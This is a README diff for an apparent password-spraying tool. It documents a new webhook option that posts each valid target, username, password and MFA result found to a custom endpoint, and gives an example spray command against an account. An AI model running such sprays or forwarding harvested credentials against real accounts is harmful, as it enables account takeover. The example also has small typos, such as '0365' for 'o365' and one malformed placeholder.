@@ -7,9 +7,35 @@ SprayCannon supports webhooks to notify you when a spray has found a valid set o
 - Discord
 - Google Chat
 - Slack
+- Custom endpoints
 
 #### Example:
 `spraycannon -s o365 -u myuser@outlook.com -p password1 --webhook https://your.webhook.office.com/webho...`
+
+
+#### Custom endpoints(expirimental)
+To send webhooks to custom endpoints, you need to use the --webhookcard flag.
+
+Placeholders have been allocated for each exportable item: 
+```
+-%- TARGET -%-
+-%- USERNAME -%-
+-%- PASSWORD -%-
+-%- MFA -%-
+```
+
+Example ( with multiline shell support ): 
+```
+spraycannon -s 0365 -u myuser@mydomain.com -p password1 --webhook https://webhook.mydomain.com/webhookurl/sumbithere \
+--webhookcard "Target: -% TARGET -%-
+-%- USERNAME -%-
+-%- PASSWORD -%-
+-%- MFA -%-"
+```
+
+
+
+
 
 
 
